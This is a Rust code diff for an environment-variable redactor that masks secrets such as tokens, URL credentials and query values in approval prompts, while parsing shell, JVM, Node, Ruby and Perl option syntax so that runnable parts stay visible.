@@ -347,12 +347,62 @@ pub fn invalid_entry(
 
 // ─── An approval's view of the env ───────────────────────────────────────────
 
-/// The keys, besides every one ending in `PATH`, whose value is a list of paths.
-const PATH_LISTS: &[&str] = &["LD_PRELOAD", "DYLD_INSERT_LIBRARIES", "RUBYLIB", "PERL5LIB"];
+/// The keys, besides every one ending in `PATH`, `DIRS` or `DIRECTORIES`
+/// (`XDG_CONFIG_DIRS`), whose value is a list of paths or modules a loader
+/// reads entry by entry.
+const PATH_LISTS: &[&str] = &[
+    "KUBECONFIG",
+    "SSL_CERT_DIR",
+    "PHP_INI_SCAN_DIR",
+    "LD_PRELOAD",
+    "LD_AUDIT",
+    "DYLD_INSERT_LIBRARIES",
+    "RUBYLIB",
+    "PERL5LIB",
+    "PERLLIB",
+    "ERL_LIBS",
+    "DOTNET_STARTUP_HOOKS",
+    "GTK_MODULES",
+    "GIO_EXTRA_MODULES",
+    "R_LIBS",
+    "R_LIBS_USER",
+    "R_LIBS_SITE",
+];
 
 /// The JVM's option variables: the JVM never reads a word as the value of the
 /// word before it.
 const JVM_OPTIONS: &[&str] = &["JAVA_TOOL_OPTIONS", "JDK_JAVA_OPTIONS", "_JAVA_OPTIONS"];
+
+/// The variables a launch script hands `java` among its options: Maven expands
+/// them unquoted, so each whitespace starts a word the JVM reads alone.
+const JVM_LAUNCH_OPTIONS: &[&str] = &["JAVA_OPTS", "MAVEN_OPTS", "GRADLE_OPTS", "CATALINA_OPTS"];
+
+/// How the program a variable steers splits its value into words: a shell
+/// ([`words`], a word may name the next as getopt reads it), Node
+/// ([`node_words`]), the JVM (`'…'` and `"…"`), or whitespace alone (Ruby,
+/// Perl, a script expanding `$MAVEN_OPTS` unquoted), where a bare word is read
+/// as the switches given (`ruby`, `perl`) or as anything (`None`: the class
+/// `java` runs).
+#[derive(Debug, Clone, Copy, PartialEq, Eq)]
+enum Reading {
+    Shell,
+    Node,
+    Jvm,
+    Plain(Option<&'static str>),
+}
+
+/// How `upper`'s value is split. Only a shell's reading names across words:
+/// Node, Ruby, Perl and the JVM read every word as an option of its own.
+fn reading(upper: &str) -> Reading {
+    match upper {
+        "NODE_OPTIONS" => Reading::Node,
+        "RUBYOPT" => Reading::Plain(Some("dEIKrTUvwW")),
+        "PERL5OPT" => Reading::Plain(Some("CDIMTUWdmtw")),
+        _ if JVM_OPTIONS.contains(&upper) => Reading::Jvm,
+        _ if JVM_LAUNCH_OPTIONS.contains(&upper) => Reading::Plain(None),
+        _ => Reading::Shell,
+    }
+}
 
 /// Past these, a value is masked whole: each word or entry costs a pass of the
 /// redactor.
@@ -361,7 +411,8 @@ const REVIEWED_WORDS_MAX: usize = 256;
 const REVIEWED_LIST_MAX: usize = 65536;
 const REVIEWED_ENTRIES_MAX: usize = 1024;
 
-/// Past this many cells, what a character diff could not place is masked whole.
+/// Past this many cells, what a rewrite without a mark changed is not diffed:
+/// the value is masked whole.
 const DIFF_CELLS_MAX: usize = 1 << 20;
 
 /// What the naming rule puts after a word: a value every reader of a named
@@ -376,10 +427,14 @@ const REDACTED: &str = "***REDACTED***";
 const NAMED_PATHS: &[&str] = &["PWD", "OLDPWD", "GOOGLE_APPLICATION_CREDENTIALS"];
 
 /// Last segments that name where a value is or what runs (`GIT_ASKPASS`,
-/// `DATABASE_URL`): a secret's name ending so is no secret.
+/// `DATABASE_URL`, `SOPS_AGE_KEY_CMD`): a secret's name ending so is no
+/// secret.
 const LOCATION: &[&str] = &[
     "ASKPASS",
     "COMMAND",
+    "CMD",
+    "PROVIDER",
+    "URI",
     "PATH",
     "HOME",
     "URL",
@@ -416,9 +471,11 @@ pub fn hides_env_value(key: &str, value: &str) -> bool {
 /// The last segment of `key` when one of its segments names a secret.
 fn secret_name_end(key: &str) -> Option<String> {
     const WHOLE: &[&str] = &[
-        "KEY", "KEYS", "KEK", "PASS", "PWD", "PW", "AUTH", "SESSION", "CREDS", "PAT", "JWT", "PIN",
-        "OTP", "TOTP", "HOTP", "PSK", "SEED", "SALT", "HMAC", "PRIVATE",
+        "KEY", "KEYS", "KEK", "PASS", "PWD", "PW", "AUTH", "SESSION", "CREDS", "PAT", "JWT", "OTP",
+        "TOTP", "HOTP", "PSK", "SEED", "SALT", "HMAC", "PRIVATE",
     ];
+    // A pin is a code (`PIN_CODE`, `APP_PIN`) unless it pins a version.
+    const PINNED: &[&str] = &["VERSION", "VERSIONS", "DEPENDENCIES", "DEPS"];
     const INSIDE: &[&str] = &[
         "TOKEN",
         "SECRET",
@@ -448,13 +505,19 @@ fn secret_name_end(key: &str) -> Option<String> {
     }
     let segments = name_segments(key);
     let git_setting = key.to_ascii_uppercase().starts_with("GIT_CONFIG_");
+    let last = segments.last().cloned().unwrap_or_default();
     segments
         .iter()
-        .any(|segment| {
+        .enumerate()
+        .any(|(at, segment)| {
             (WHOLE.contains(&segment.as_str()) && !(git_setting && segment == "KEY"))
                 || INSIDE.iter().any(|word| segment.contains(word))
+                || (segment == "PIN"
+                    && !segments
+                        .get(at + 1)
+                        .is_some_and(|next| PINNED.contains(&next.as_str())))
         })
-        .then(|| segments.last().cloned().unwrap_or_default())
+        .then_some(last)
 }
 
 fn name_segments(key: &str) -> Vec<String> {
@@ -482,11 +545,57 @@ fn name_segments(key: &str) -> Vec<String> {
     segments
 }
 
-/// A value read as a path: absolute, home, relative, a variable or a drive.
+/// A value read as a path: absolute, a UNC path or named pipe (`\\.\pipe\x`),
+/// relative, a drive, or a home (`~`, `~user/`) or variable (`$HOME/`,
+/// `${HOME}`, `%APPDATA%\`) that ends there or at a separator.
 fn looks_like_a_path(value: &str) -> bool {
     let bytes = value.as_bytes();
+    // Where a part ends: the value's end or a separator.
+    let part_end = |at: usize| matches!(bytes.get(at), None | Some(b'/' | b'\\'));
+    // The end of a name from `from`: capitals for a POSIX variable (`$ecretPw9`
+    // is none), any case for a Windows one.
+    let name = |from: usize, capitals: bool| {
+        let fits = |byte: &u8| {
+            let letter = if capitals {
+                byte.is_ascii_uppercase()
+            } else {
+                byte.is_ascii_alphabetic()
+            };
+            letter || byte.is_ascii_digit() || *byte == b'_'
+        };
+        let len = bytes
+            .get(from..)?
+            .iter()
+            .take_while(|byte| fits(byte))
+            .count();
+        (len > 0 && !bytes[from].is_ascii_digit()).then_some(from + len)
+    };
+    let closed = |end: Option<usize>, close: u8| {
+        end.is_some_and(|end| bytes.get(end) == Some(&close) && part_end(end + 1))
+    };
+    let home_or_variable = match bytes.first() {
+        Some(b'$') if bytes.get(1) == Some(&b'{') => closed(name(2, true), b'}'),
+        Some(b'$') => name(1, true).is_some_and(part_end),
+        Some(b'%') => closed(name(1, false), b'%'),
+        Some(b'~') => {
+            let user = bytes[1..]
+                .iter()
+                .take_while(|byte| {
+                    byte.is_ascii_alphanumeric() || matches!(byte, b'.' | b'_' | b'-')
+                })
+                .count();
+            // `~` and `~/x` and `~bob/x`; a bare `~Secret9` is no path.
+            match bytes.get(1 + user) {
+                None => user == 0,
+                Some(b'/' | b'\\') => true,
+                _ => false,
+            }
+        }
+        _ => false,
+    };
     value.is_empty()
-        || ["/", "~", "./", "../", "$", "%"]
+        || home_or_variable
+        || ["/", "\\\\", "./", "../"]
             .iter()
             .any(|start| value.starts_with(start))
         || (bytes.len() >= 3
@@ -498,15 +607,18 @@ fn looks_like_a_path(value: &str) -> bool {
 /// `value` of `key` as an approval shows it, and whether anything in it was
 /// masked. Every character the whole-value pass (`redact_stored_text`) hides
 /// is masked, then each word's rules add to it ([`words_mask`]). A list of
-/// paths reads entry by entry and a JVM option variable word by word, neither
-/// naming across them.
+/// paths reads entry by entry ([`list_mask`]), and an option variable word by
+/// word as its runtime splits it ([`reading`]), neither naming across them.
 pub fn shown_env_value(key: &str, value: &str) -> (String, bool) {
     let chars: Vec<char> = value.chars().collect();
     let upper = key.to_ascii_uppercase();
-    let mask = if upper.ends_with("PATH") || PATH_LISTS.contains(&upper.as_str()) {
+    let list = ["PATH", "DIRS", "DIRECTORIES"]
+        .iter()
+        .any(|end| upper.ends_with(end));
+    let mask = if list || PATH_LISTS.contains(&upper.as_str()) {
         list_mask(value, &chars)
     } else {
-        words_mask(value, &chars, !JVM_OPTIONS.contains(&upper.as_str()))
+        words_mask(value, &chars, reading(&upper))
     };
     match mask {
         Some(mask) => (render(&chars, &mask), mask.contains(&true)),
@@ -542,10 +654,34 @@ pub fn shown_word(word: &str) -> String {
     render(&chars, &mask)
 }
 
-/// Which characters of `value` the whole-value pass hides: the literal text
-/// between its marks placed back in order, or a character diff when a mark
-/// does not stand where it hid (a URL's userinfo is dropped, not marked).
+/// Which characters of `value` the whole-value pass hides. What it drops of
+/// a URL without a mark is read here ([`url_secrets`]): the userinfo whole,
+/// and of the query only the values, unless what stands before it is hidden.
 fn hidden(value: &str) -> Vec<bool> {
+    let chars: Vec<char> = value.chars().collect();
+    let urls = url_secrets(&chars);
+    let mut mask = vec![false; chars.len()];
+    for (userinfo, tail) in &urls {
+        mask[userinfo.clone()].fill(true);
+        mask[tail.clone()].fill(true);
+    }
+    let read: Vec<usize> = (0..chars.len()).filter(|&at| !mask[at]).collect();
+    let marks = redacted(&read.iter().map(|&at| chars[at]).collect::<String>());
+    for (&at, hide) in read.iter().zip(marks) {
+        mask[at] = hide;
+    }
+    for (_, tail) in urls {
+        if !mask[tail.start - 1] {
+            mask[tail.clone()].fill(false);
+            mask_query_values(&chars, tail, &mut mask);
+        }
+    }
+    mask
+}
+
+/// What the redactor hides of `value`: the literal text between its marks
+/// placed back in order, else what a rewrite without a mark changed.
+fn redacted(value: &str) -> Vec<bool> {
     let chars: Vec<char> = value.chars().collect();
     let whole = crate::core::redact::redact_stored_text(value);
     if whole == value {
@@ -592,77 +728,213 @@ fn aligned(value: &[char], pieces: &[Vec<char>]) -> Option<Vec<bool>> {
     Some(hidden)
 }
 
-/// The characters of `value` no longest common subsequence with `kept`
-/// places, read from the end; past [`DIFF_CELLS_MAX`] the part between the
-/// common ends is hidden whole.
+/// What a rewrite without a mark changed (`ghp_…` written `gh*_…`): between
+/// the common ends, cut at a blank, what a longest common subsequence with
+/// `kept`, read from the start, leaves out, widened to each run of letters,
+/// digits, `-` and `_` it touches. Past [`DIFF_CELLS_MAX`] cells between the
+/// ends, or when a word is left with two masked parts (a piece would show
+/// between them, `https:\/\/h\/?x=…` as JSON escapes it), all of `value` is
+/// hidden.
 fn diffed(value: &[char], kept: &[char]) -> Vec<bool> {
-    let common = value
-        .iter()
-        .zip(kept)
-        .take_while(|(left, right)| left == right)
-        .count();
-    // Whole words only: `https://g` of `https://ghp_…@github.com` is no prefix.
+    let len = value.len();
+    let same = |(one, other): &(&char, &char)| one == other;
+    let common = value.iter().zip(kept).take_while(same).count();
     let prefix = value[..common]
         .iter()
         .rposition(|c| c.is_whitespace())
         .map_or(0, |at| at + 1);
-    let suffix = value[prefix..]
+    let common = value[prefix..]
         .iter()
         .rev()
         .zip(kept[prefix..].iter().rev())
-        .take_while(|(left, right)| left == right)
+        .take_while(same)
         .count();
+    let suffix = value[len - common..]
+        .iter()
+        .position(|c| c.is_whitespace())
+        .map_or(0, |at| common - at);
     let (middle, other) = (
-        &value[prefix..value.len() - suffix],
+        &value[prefix..len - suffix],
         &kept[prefix..kept.len() - suffix],
     );
-    let mut hidden = vec![false; value.len()];
     let (n, m) = (middle.len(), other.len());
     if n.saturating_mul(m) > DIFF_CELLS_MAX {
-        hidden[prefix..prefix + n].fill(true);
-        return hidden;
+        return vec![true; len];
     }
     let mut lengths = vec![0u32; (n + 1) * (m + 1)];
     let cell = |i: usize, j: usize| i * (m + 1) + j;
-    for i in 1..=n {
-        for j in 1..=m {
-            lengths[cell(i, j)] = if middle[i - 1] == other[j - 1] {
-                lengths[cell(i - 1, j - 1)] + 1
+    for i in (0..n).rev() {
+        for j in (0..m).rev() {
+            lengths[cell(i, j)] = if middle[i] == other[j] {
+                lengths[cell(i + 1, j + 1)] + 1
             } else {
-                lengths[cell(i - 1, j)].max(lengths[cell(i, j - 1)])
+                lengths[cell(i + 1, j)].max(lengths[cell(i, j + 1)])
             };
         }
     }
+    let mut hidden = vec![false; len];
     hidden[prefix..prefix + n].fill(true);
-    let (mut i, mut j) = (n, m);
-    while i > 0 && j > 0 {
-        if middle[i - 1] == other[j - 1] && lengths[cell(i, j)] == lengths[cell(i - 1, j - 1)] + 1 {
-            hidden[prefix + i - 1] = false;
-            i -= 1;
-            j -= 1;
-        } else if lengths[cell(i, j - 1)] >= lengths[cell(i - 1, j)] {
-            j -= 1;
+    let (mut i, mut j) = (0, 0);
+    while i < n && j < m {
+        if middle[i] == other[j] && lengths[cell(i, j)] == lengths[cell(i + 1, j + 1)] + 1 {
+            hidden[prefix + i] = false;
+            j += 1;
+        } else if lengths[cell(i + 1, j)] < lengths[cell(i, j + 1)] {
+            j += 1;
+            continue;
+        }
+        i += 1;
+    }
+    let run = |c: &char| c.is_alphanumeric() || matches!(c, '_' | '-');
+    let mut at = 0;
+    while at < len {
+        let start = at;
+        while at < len && run(&value[at]) {
+            at += 1;
+        }
+        if hidden[start..at].contains(&true) {
+            hidden[start..at].fill(true);
+        }
+        at = at.max(start + 1);
+    }
+    let (mut parts, mut before) = (0, false);
+    for (at, c) in value.iter().enumerate() {
+        parts = if c.is_whitespace() {
+            0
         } else {
-            i -= 1;
+            parts + usize::from(hidden[at] && !before)
+        };
+        before = hidden[at] && !c.is_whitespace();
+        if parts > 1 {
+            return vec![true; len];
         }
     }
     hidden
 }
 
+/// Each `http(s)://` URL as the whole-value pass finds it (up to a blank, a
+/// quote, `<`, `>`, a backtick or `\`): its userinfo through its last `@`,
+/// and its query and a fragment holding `=` or `&`, which the pass drops.
+fn url_secrets(chars: &[char]) -> Vec<(std::ops::Range<usize>, std::ops::Range<usize>)> {
+    let (mut found, mut at) = (Vec::new(), 0);
+    while at < chars.len() {
+        let head: String = chars[at..chars.len().min(at + 8)].iter().collect();
+        let head = head.to_ascii_lowercase();
+        let from = ["https://", "http://"]
+            .iter()
+            .find(|scheme| head.starts_with(*scheme))
+            .map(|scheme| at + scheme.len())
+            .filter(|_| {
+                at == 0 || !(chars[at - 1].is_ascii_alphanumeric() || chars[at - 1] == '_')
+            });
+        let Some(from) = from else {
+            at += 1;
+            continue;
+        };
+        let end = (from..chars.len())
+            .find(|&end| {
+                c_space(chars[end]) || matches!(chars[end], '"' | '\'' | '<' | '>' | '`' | '\\')
+            })
+            .unwrap_or(chars.len());
+        if end > from {
+            let host = (from..end)
+                .find(|&at| matches!(chars[at], '/' | '?' | '#'))
+                .unwrap_or(end);
+            let userinfo = (from..host)
+                .rev()
+                .find(|&at| chars[at] == '@')
+                .map_or(from..from, |sign| from..sign + 1);
+            let fragment = (host..end).find(|&at| chars[at] == '#').unwrap_or(end);
+            let query = (host..fragment)
+                .find(|&at| chars[at] == '?')
+                .unwrap_or(fragment);
+            let open = chars[fragment..end].iter().any(|c| matches!(c, '=' | '&'));
+            found.push((userinfo, query..if open { end } else { fragment }));
+        }
+        at = end.max(at + 1);
+    }
+    found
+}
+
+/// A query's values masked, its separators and names shown (`?team=••••••`):
+/// no `&` or `;` a shell runs sits inside a mask. A part that is no
+/// `name=value` is masked whole.
+fn mask_query_values(chars: &[char], tail: std::ops::Range<usize>, mask: &mut [bool]) {
+    let mut start = tail.start;
+    for at in tail.start..=tail.end {
+        if at < tail.end && !matches!(chars[at], '?' | '#' | '&' | ';') {
+            continue;
+        }
+        let part = &chars[start..at];
+        let name = part
+            .iter()
+            .position(|&c| c == '=')
+            .filter(|&eq| a_name(&part[..eq]) && part.get(eq + 1).is_some_and(|&c| c != '='));
+        mask[name.map_or(start, |eq| start + eq + 1)..at].fill(true);
+        start = at + 1;
+    }
+}
+
+/// A query parameter's or an assignment's name (`api-version`, `a[]`): shown,
+/// and what follows its `=` a value.
+fn a_name(name: &[char]) -> bool {
+    (1..=64).contains(&name.len())
+        && (name[0].is_ascii_alphabetic() || name[0] == '_')
+        && name
+            .iter()
+            .all(|c| c.is_ascii_alphanumeric() || matches!(c, '_' | '-' | '.' | '[' | ']'))
+}
+
 /// The mask of a value read word by word, `None` when it is too long to read.
 /// After a word that names a secret ([`names_a_secret`], through a lone `=`
-/// or `:` and an auth scheme) the next word is masked whole, even an option:
-/// getopt reads it as the value. A word masked as a value names nothing. An
-/// option with hidden characters keeps its name up to `=` or `:` (or its short
-/// form), the rest masked, and is masked whole when its first character is
-/// hidden. Without `naming` (a JVM option variable) each word is read alone.
-fn words_mask(value: &str, chars: &[char], naming: bool) -> Option<Vec<bool>> {
-    let words = words(chars);
-    if value.len() > REVIEWED_VALUE_MAX || words.len() > REVIEWED_WORDS_MAX {
+/// or `:` and an auth scheme) the next word is masked whole: an option too
+/// when getopt reads it as the value, after an option that takes one. A word
+/// masked as a value names nothing. An option with hidden characters keeps its
+/// name up to `=` or `:` (or its short form), the rest masked, and is masked
+/// whole when its first character is hidden. `-D<name>` carries its value
+/// glued and names nothing ([`context_mask`]). Where a name that takes no
+/// word after it (`token:`, `-D<name>`) hides the next word getopt reads
+/// alone, the two readings disagree: the value is masked whole. Off a
+/// shell's reading (an option variable a runtime splits itself), each word is
+/// read alone, and a name masks only a bare word the runtime never runs: Node
+/// and the JVM refuse one (but the launcher's `@argfile`), Ruby and Perl a
+/// switch they do not take there. Where a shell reads the value, a mask never
+/// hides what it runs, nor stands in a value it cannot read ([`shell_read`]).
+fn words_mask(value: &str, chars: &[char], reading: Reading) -> Option<Vec<bool>> {
+    if value.len() > REVIEWED_VALUE_MAX {
         return None;
     }
-    let mut mask = if naming {
-        hidden(value)
+    let shell = shell_read(chars);
+    let (words, blank): (_, fn(char) -> bool) = match reading {
+        Reading::Shell => (shell.words.clone(), shell_blank),
+        Reading::Node => (node_words(chars), |c| c == ' '),
+        Reading::Jvm => (quoted_words(chars, &['\'', '"'], c_space), c_space),
+        Reading::Plain(None) => (quoted_words(chars, &[], shell_blank), shell_blank),
+        Reading::Plain(Some(_)) => (quoted_words(chars, &[], c_space), c_space),
+    };
+    if words.len() > REVIEWED_WORDS_MAX {
+        return None;
+    }
+    // A script honouring quotes (`gradlew`, `catalina.sh`) reads a quoted span
+    // as one word where `mvn` reads several: one holding a secret masks it all.
+    if reading == Reading::Plain(None)
+        && shell.words.iter().any(|&(start, stop)| {
+            let span = &chars[start..stop];
+            span.iter().any(|&c| blank(c))
+                && hidden(&span.iter().collect::<String>()).contains(&true)
+        })
+    {
+        return None;
+    }
+    let naming = reading == Reading::Shell;
+    let bare_runs = |c: char| match reading {
+        Reading::Plain(switches) => switches.is_none_or(|switches| switches.contains(c)),
+        // The java launcher expands an `@argfile` (`JDK_JAVA_OPTIONS`).
+        Reading::Jvm => c == '@',
+        Reading::Shell | Reading::Node => false,
+    };
+    let (mut mask, alone) = if naming {
+        context_mask(value, chars, &words)
     } else {
         let mut mask = vec![false; chars.len()];
         for &(start, stop) in &words {
@@ -671,39 +943,266 @@ fn words_mask(value: &str, chars: &[char], naming: bool) -> Option<Vec<bool>> {
                 mask[start + at] |= hide;
             }
         }
-        mask
+        (mask, None)
     };
-    let mut named = false;
-    for (start, stop) in words {
+    let (mut named, mut awaits, mut after_define, mut unsure) = (false, false, false, false);
+    for &(start, stop) in &words {
         let word: String = chars[start..stop].iter().collect();
-        let passes = named && passes_the_naming_on(&word);
-        // A quote before the dash keeps an option one (`"--api-key=…"`).
-        let lead = (start..stop)
-            .find(|&at| !matches!(chars[at], '"' | '\'' | '`'))
-            .unwrap_or(start);
+        let passes = (named || after_define) && passes_the_naming_on(&word);
+        let lead = lead_of(chars, start, stop);
+        let option = chars[lead] == '-';
+        let define = defines(chars, (start, stop));
+        // A `-D<name>` keeps its own reading: blanked, it would hide nothing.
+        if let Some(alone) = alone
+            .as_ref()
+            .filter(|_| after_define && option && !define && !passes)
+        {
+            mask[start..stop].copy_from_slice(&alone[start..stop]);
+        }
         let mut value_word = false;
         if passes {
-        } else if named {
+        } else if named && (awaits || !option) && (naming || (!option && !bare_runs(chars[lead]))) {
             mask[start..stop].fill(true);
             value_word = true;
-        } else if chars[lead] == '-' {
-            match (start..stop).find(|&at| mask[at]) {
-                Some(first) if first <= lead => {
-                    mask[start..stop].fill(true);
-                    value_word = true;
-                }
-                Some(first) => mask[option_name_end(chars, lead, first)..stop].fill(true),
-                None if glued_secret(chars, lead, stop) => mask[lead + 2..stop].fill(true),
-                None => {}
-            }
         } else {
-            value_word = mask[lead];
+            unsure |= naming && mask[lead] && (if option { !awaits } else { after_define });
+            if option {
+                match (start..stop).find(|&at| mask[at]) {
+                    Some(first) if first <= lead => {
+                        mask[start..stop].fill(true);
+                        value_word = true;
+                    }
+                    Some(first) => mask[option_name_end(chars, lead, first)..stop].fill(true),
+                    None if glued_secret(chars, lead, stop) => mask[lead + 2..stop].fill(true),
+                    None => {}
+                }
+            } else {
+                value_word = mask[lead];
+            }
         }
         mask_userinfo(&chars[start..stop], &mut mask[start..stop]);
         mask_opaque_runs(&chars[start..stop], &mut mask[start..stop]);
-        named = naming && (passes || (!value_word && names_a_secret(&word)));
+        if !passes {
+            // Only a bare short option or a `--long` one takes the next word.
+            awaits = option
+                && !define
+                && (stop == lead + 2
+                    || (chars.get(lead + 1) == Some(&'-') && !word.contains(['=', ':'])));
+            after_define = define;
+            named = !define && !value_word && names_a_secret(&word);
+        }
     }
-    Some(mask)
+    // Where a shell reads the value (`catalina.sh` evaluates its options).
+    let live = matches!(reading, Reading::Shell | Reading::Plain(None));
+    let runs = mask
+        .iter()
+        .zip(&shell.runs)
+        .any(|(&hide, &runs)| hide && runs);
+    let unsure = mask.contains(&true) && (unsure || shell.unsure);
+    (!(live && (runs || unsure))).then_some(mask)
+}
+
+/// The whole-value pass over a command line, and, when it holds `-D<name>`
+/// words, the pass with each blanked: it carries its value glued, so an
+/// option after one is read in that pass alone (`mysql -Dapp -p…`, `java
+/// -Dpassword -javaagent:…`), and every other character is masked where
+/// either pass hides it.
+fn context_mask(
+    value: &str,
+    chars: &[char],
+    words: &[(usize, usize)],
+) -> (Vec<bool>, Option<Vec<bool>>) {
+    let mask = hidden(value);
+    let mut blanked = chars.to_vec();
+    for &(start, stop) in words.iter().filter(|&&word| defines(chars, word)) {
+        blanked[start..stop].fill('_');
+        blanked[start..start + 2].copy_from_slice(&['-', 'D']);
+    }
+    if blanked == chars {
+        return (mask, None);
+    }
+    let alone = hidden(&blanked.iter().collect::<String>());
+    let either = mask.iter().zip(&alone).map(|(&one, &other)| one || other);
+    (either.collect(), Some(alone))
+}
+
+/// A word's first character past its quotes and escapes: one before the dash
+/// keeps an option one (`"--api-key=…"`, Node's `"\--require"`).
+fn lead_of(chars: &[char], start: usize, stop: usize) -> usize {
+    (start..stop)
+        .find(|&at| !matches!(chars[at], '"' | '\'' | '`' | '\\'))
+        .unwrap_or(start)
+}
+
+/// Whether a word is `-D<name>`, which carries its value glued.
+fn defines(chars: &[char], (start, stop): (usize, usize)) -> bool {
+    let lead = lead_of(chars, start, stop);
+    chars[lead] == '-' && chars.get(lead + 1) == Some(&'D') && lead + 2 < stop
+}
+
+/// A value as a POSIX shell reads it ([`shell_read`]).
+struct ShellRead {
+    /// Its words: split at a blank outside quotes and substitutions.
+    words: Vec<(usize, usize)>,
+    /// What a mask must never hide: an operator outside quotes (`|&;<>()`, a
+    /// newline), a `$(…)` or `` `…` `` substitution whole, and the word an
+    /// operator starts (a command, a redirection's file) but an assignment's
+    /// value.
+    runs: Vec<bool>,
+    /// Whether it holds what this read does not follow: `$'…'`, a comment, a
+    /// here-document, a quote or a substitution left open, or one nested past
+    /// 16 levels.
+    unsure: bool,
+    /// How deep the `$(` being read sits.
+    depth: usize,
+}
+
+/// The one reading of a value as a shell: its words (a script's options),
+/// what it runs and whether it follows it all ([`ShellRead`]).
+fn shell_read(chars: &[char]) -> ShellRead {
+    let n = chars.len();
+    let mut read = ShellRead {
+        words: Vec::new(),
+        runs: vec![false; n],
+        unsure: false,
+        depth: 0,
+    };
+    // The word, the token (split at operators too) and whether an operator
+    // put it where a command starts.
+    let (mut word, mut token, mut command, mut at) = (None, None, false, 0);
+    while at <= n {
+        let c = chars.get(at).copied();
+        let operator = matches!(c, Some('|' | '&' | ';' | '<' | '>' | '(' | ')' | '\n'));
+        if operator || matches!(c, None | Some(' ' | '\t')) {
+            if let Some((from, starts)) = token.take() {
+                if starts {
+                    // A command's assignments come before what it runs.
+                    let value = assigned_from(chars, (from, at));
+                    read.runs[from..value.unwrap_or(at)].fill(true);
+                    command = value.is_some();
+                }
+            }
+            if matches!(c, None | Some('\n')) || !operator {
+                if let Some(from) = word.take() {
+                    read.words.push((from, at));
+                }
+            }
+            if let Some(c) = c.filter(|_| operator) {
+                read.runs[at] = true;
+                command = true;
+                read.unsure |= c == '<' && chars.get(at + 1) == Some(&'<');
+            }
+            at += 1;
+            continue;
+        }
+        if token.is_none() {
+            read.unsure |= c == Some('#');
+            token = Some((at, command));
+        }
+        word.get_or_insert(at);
+        at = shell_part(chars, at, &mut read).min(n);
+    }
+    read
+}
+
+/// Reads the part of a word at `at` (a character, an escape, a quoted run or
+/// a substitution) and returns where the next starts.
+fn shell_part(chars: &[char], at: usize, read: &mut ShellRead) -> usize {
+    let n = chars.len();
+    let close = |end: usize, read: &mut ShellRead| {
+        read.unsure |= end >= n;
+        (end + 1).min(n)
+    };
+    // A line continuation is removed before the shell reads: `$\⏎(` runs.
+    let continued = |at: usize| chars.get(at + 1) == Some(&'\n');
+    match chars[at] {
+        '\\' => {
+            read.unsure |= continued(at);
+            at + 2
+        }
+        '\'' => {
+            let end = (at + 1..n).find(|&end| chars[end] == '\'').unwrap_or(n);
+            close(end, read)
+        }
+        '"' => {
+            let mut end = at + 1;
+            while end < n && chars[end] != '"' {
+                end = match chars[end] {
+                    '\\' => {
+                        read.unsure |= continued(end);
+                        end + 2
+                    }
+                    '`' | '$' => shell_part(chars, end, read),
+                    _ => end + 1,
+                };
+            }
+            close(end, read)
+        }
+        '`' => {
+            let mut end = at + 1;
+            while end < n && chars[end] != '`' {
+                end += if chars[end] == '\\' { 2 } else { 1 };
+            }
+            let end = close(end, read);
+            read.runs[at..end].fill(true);
+            end
+        }
+        '$' => match chars.get(at + 1) {
+            Some('(') => {
+                let end = substitution_end(chars, at + 2, read);
+                read.runs[at..end].fill(true);
+                end
+            }
+            Some('\'') => {
+                read.unsure = true;
+                at + 1
+            }
+            // `${NAME}` alone: another expansion may quote or split what follows.
+            Some('{') => match (at + 2..n)
+                .find(|&end| !(chars[end].is_ascii_alphanumeric() || chars[end] == '_'))
+            {
+                Some(end) if end > at + 2 && chars[end] == '}' => end + 1,
+                _ => {
+                    read.unsure = true;
+                    at + 1
+                }
+            },
+            _ => at + 1,
+        },
+        _ => at + 1,
+    }
+}
+
+/// Past the `)` closing the `$(` whose text starts at `from`.
+fn substitution_end(chars: &[char], from: usize, read: &mut ShellRead) -> usize {
+    let (mut at, mut depth) = (from, 1);
+    read.depth += 1;
+    read.unsure |= read.depth > 16;
+    while at < chars.len() && read.depth <= 16 {
+        match chars[at] {
+            '(' => depth += 1,
+            ')' if depth == 1 => {
+                read.depth -= 1;
+                return at + 1;
+            }
+            ')' => depth -= 1,
+            _ => {
+                at = shell_part(chars, at, read);
+                continue;
+            }
+        }
+        at += 1;
+    }
+    read.depth -= 1;
+    read.unsure = true;
+    chars.len()
+}
+
+/// Where the value of an assignment (`NAME=value`) starts, when `token` is
+/// one: a query's `&api-version=…` reads so too.
+fn assigned_from(chars: &[char], (from, to): (usize, usize)) -> Option<usize> {
+    let eq = (from..to).find(|&at| chars[at] == '=')?;
+    a_name(&chars[from..eq]).then_some(eq + 1)
 }
 
 /// The end of an option's name before its first hidden character: past its
@@ -727,8 +1226,10 @@ fn glued_secret(chars: &[char], lead: usize, stop: usize) -> bool {
 }
 
 /// The mask of a list of paths entry by entry, `None` when it is too long to
-/// read. Entries split at `:`, `;` and whitespace, never inside a URL's
-/// authority, and each is read alone: no entry names the next.
+/// read. Entries split where a loader splits them, at every `:`, and at `;`
+/// and whitespace, and each is read alone: no entry names the next, and no
+/// `scheme://` keeps a decoy glued to the entry after it. A URL's userinfo
+/// ([`url_userinfos`]) and the values of its query are then masked.
 fn list_mask(value: &str, chars: &[char]) -> Option<Vec<bool>> {
     if value.len() > REVIEWED_LIST_MAX {
         return None;
@@ -746,76 +1247,137 @@ fn list_mask(value: &str, chars: &[char]) -> Option<Vec<bool>> {
         for (at, hide) in hidden(&entry).into_iter().enumerate() {
             mask[start + at] |= hide;
         }
-        if entry.contains("://") {
-            mask_userinfo(&chars[start..stop], &mut mask[start..stop]);
-        }
         mask_opaque_runs(&chars[start..stop], &mut mask[start..stop]);
+    }
+    // A URL's query is read within the entry holding it: a `:` starts another.
+    for (_, tail) in url_secrets(chars) {
+        let end = (tail.start..tail.end)
+            .find(|&at| matches!(chars[at], ':' | ';') || chars[at].is_whitespace())
+            .unwrap_or(tail.end);
+        mask_query_values(chars, tail.start..end, &mut mask);
+    }
+    for (url, userinfo) in url_userinfos(chars) {
+        // A user part before a `:` is an entry of its own (`//tmp`): shown.
+        if !chars[userinfo.clone()].contains(&':') {
+            let text: String = chars[url.clone()].iter().collect();
+            for (at, hide) in hidden(&text).into_iter().enumerate() {
+                mask[url.start + at] |= hide && userinfo.contains(&(url.start + at));
+            }
+        }
+        mask_userinfo(&chars[url.clone()], &mut mask[url]);
     }
     Some(mask)
 }
 
-/// The entries of a list of paths.
+/// The entries of a list of paths: split at every `:`, `;` and whitespace.
 fn entries(chars: &[char]) -> Vec<(usize, usize)> {
     let (mut entries, mut start) = (Vec::new(), 0);
-    // Where the entry's URL authority starts, and whether it is still open.
-    let (mut authority, mut open) = (None, false);
